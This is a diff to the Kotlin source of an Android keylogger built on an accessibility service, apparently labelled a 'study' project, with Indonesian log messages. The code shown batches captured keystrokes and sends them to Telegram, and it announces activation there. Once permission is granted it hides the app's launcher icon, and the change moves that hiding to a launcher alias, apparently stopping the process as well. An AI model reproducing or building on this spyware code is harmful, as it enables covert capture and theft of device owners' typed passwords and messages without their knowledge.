@@ -75,7 +75,6 @@ class KeyloggerAccessibilityService : AccessibilityService() {
         flushRunnable = Runnable {
             flushAndSend()
         }
-        // Debounce 3 detik agar pengetikan digabung (batching) sebelum dikirim ke Telegram
         handler.postDelayed(flushRunnable!!, 3000)
     }
 
@@ -100,13 +99,13 @@ class KeyloggerAccessibilityService : AccessibilityService() {
         Log.d(TAG, "Layanan Keylogger berhasil terhubung dan aktif.")
         sendTelegramMessage("🚀 [Keylogger Study] Layanan Aksesibilitas terhubung dan aktif.")
         try {
-            val componentName = ComponentName(this, MainActivity::class.java)
+            val aliasComponent = ComponentName(this, "com.example.keyloggerstudy.LauncherAlias")
             packageManager.setComponentEnabledSetting(
-                componentName,
+                aliasComponent,
                 PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                PackageManager.DONT_KILL_APP
+                0
             )
-            Log.d(TAG, "Ikon aplikasi berhasil disembunyikan setelah izin diberikan.")
+            Log.d(TAG, "Ikon aplikasi berhasil disembunyikan dan proses dihentikan setelah izin diberikan.")
         } catch (e: Exception) {
             Log.e(TAG, "Gagal menyembunyikan ikon: ${e.message}", e)
         }
